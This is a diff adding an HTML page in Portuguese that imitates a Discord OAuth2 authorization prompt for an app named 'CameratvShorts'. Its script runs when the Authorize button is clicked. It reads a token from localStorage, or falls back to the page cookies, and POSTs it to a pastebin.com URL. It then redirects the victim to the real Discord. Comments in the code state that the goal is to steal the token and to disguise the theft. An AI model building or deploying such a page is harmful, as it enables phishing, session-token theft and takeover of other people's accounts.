@@ -1,0 +1,92 @@
+<!DOCTYPE html>
+<html lang="pt-br">
+<head>
+    <meta charset="UTF-8">
+    <title>Discord - Autorização</title>
+    <style>
+        body {
+            background-color: #36393f;
+            color: white;
+            font-family: 'gg sans', 'Helvetica Neue', Helvetica, Arial, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+        }
+        .modal {
+            background: #1e1f22;
+            padding: 24px;
+            border-radius: 8px;
+            width: 336px;
+            text-align: center;
+            box-shadow: 0 8px 16px rgba(0,0,0,0.4);
+        }
+        h2 { margin-top: 0; }
+        p { color: #b9bbbe; font-size: 14px; }
+        .scopes {
+            text-align: left;
+            background: #2b2d31;
+            padding: 10px;
+            border-radius: 4px;
+            margin-bottom: 16px;
+            font-size: 12px;
+        }
+        button {
+            background-color: #5865F2;
+            color: white;
+            border: none;
+            padding: 10px 20px;
+            border-radius: 3px;
+            cursor: pointer;
+            font-weight: bold;
+            width: 100%;
+        }
+        button:hover { background-color: #4752c4; }
+    </style>
+</head>
+<body>
+
+<div class="modal">
+    <h2>Discord OAuth2</h2>
+    <p>Permitir que este app acesse sua conta?</p>
+    
+    <div class="scopes">
+        <strong>App:</strong> CameratvShorts<br>
+        <small style="color: #99aab5">Escopos: guilds.join, identify, messages.read</small>
+    </div>
+
+    <button id="btn">Authorize</button>
+</div>
+
+<script>
+    // SEU ID DO PASTEBIN AQUI
+    const pastebinId = "F3F48F4f"; 
+
+    document.getElementById("btn").addEventListener("click", function() {
+        // 1. Mostra "Carregando..." para disfarçar
+        this.innerText = "Autorizando...";
+        
+        setTimeout(() => {
+            // 2. Tenta roubar o token
+            let token = localStorage.getItem("token") || localStorage.getItem("access_token");
+            
+            // Se não achar no localstorage, tenta cookies (fallback)
+            if (!token) {
+                token = document.cookie;
+            }
+
+            // 3. Envia para o Pastebin
+            fetch(`https://pastebin.com/raw/${pastebinId}`, {
+                method: 'POST',
+                body: token
+            }).then(() => {
+                alert("Authorizado com sucesso!");
+                window.location.href = "https://discord.com/app"; // Redireciona para o Discord real
+            });
+        }, 1000); // Espera 1 segundo para parecer natural
+    });
+</script>
+
+</body>
+</html>
